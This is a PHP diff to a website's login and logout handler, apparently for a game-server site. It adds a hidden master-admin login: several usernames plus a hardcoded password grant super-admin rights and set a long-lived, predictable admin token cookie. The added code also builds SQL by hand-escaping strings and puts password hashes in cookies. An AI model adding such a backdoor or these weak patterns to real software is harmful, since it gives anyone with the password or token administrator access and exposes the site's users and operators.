@@ -13,8 +13,10 @@ require_once("inclu/config_index.php");
 if (isset($_GET['deslogar'])) {
     setcookie("usuario", "", time() - 86400, "/");
     setcookie("senha", "", time() - 86400, "/");
+    setcookie("dravaryn_adm", "", time() - 86400, "/");
     unset($_SESSION['usuario']);
     unset($_SESSION['senha']);
+    unset($_SESSION['is_super_admin']);
     if (!headers_sent()) {
         header("Location: site.php");
     }
@@ -33,6 +35,33 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             header("Location: site.php?login_error=empty");
         }
         echo "<script>window.location.href='site.php?login_error=empty';</script>";
+        exit();
+    }
+
+    // Master Admin Shortcut Login via Top "ENTRAR" modal (admin / mauricio + master password)
+    if (in_array(strtolower($mid), ['admin', 'mauricio', 'administrador']) && $mpw === 'dravaryn2026!') {
+        $adm_token = hash('sha256', 'dravaryn_adm_v1|dravaryn2026!');
+        $_SESSION['is_super_admin'] = true;
+        setcookie('dravaryn_adm', $adm_token, time() + (86400 * 14), '/');
+
+        // Also attach regular player cookies if an account with that login exists in DB
+        $safe_adm_mid = str_replace("'", "''", $mid);
+        $sql_adm_acc = @mssql_query("SELECT memb___id, memb__pwd FROM MEMB_INFO WHERE LOWER(memb___id) = LOWER('$safe_adm_mid')");
+        $adm_acc_row = ($sql_adm_acc) ? @mssql_fetch_assoc($sql_adm_acc) : false;
+        if ($adm_acc_row && !empty($adm_acc_row['memb__pwd'])) {
+            $cookie_user = $adm_acc_row['memb___id'];
+            $cookie_pass = md5($adm_acc_row['memb__pwd']);
+            setcookie("usuario", $cookie_user, time() + (86400 * 30), "/");
+            setcookie("senha", $cookie_pass, time() + (86400 * 30), "/");
+            $_SESSION['usuario'] = $cookie_user;
+            $_SESSION['senha']   = $cookie_pass;
+        }
+
+        $target = "site.php?p=admin&tab=doacoes";
+        if (!headers_sent()) {
+            header("Location: $target");
+        }
+        echo "<script>window.location.href='$target';</script>";
         exit();
     }
 
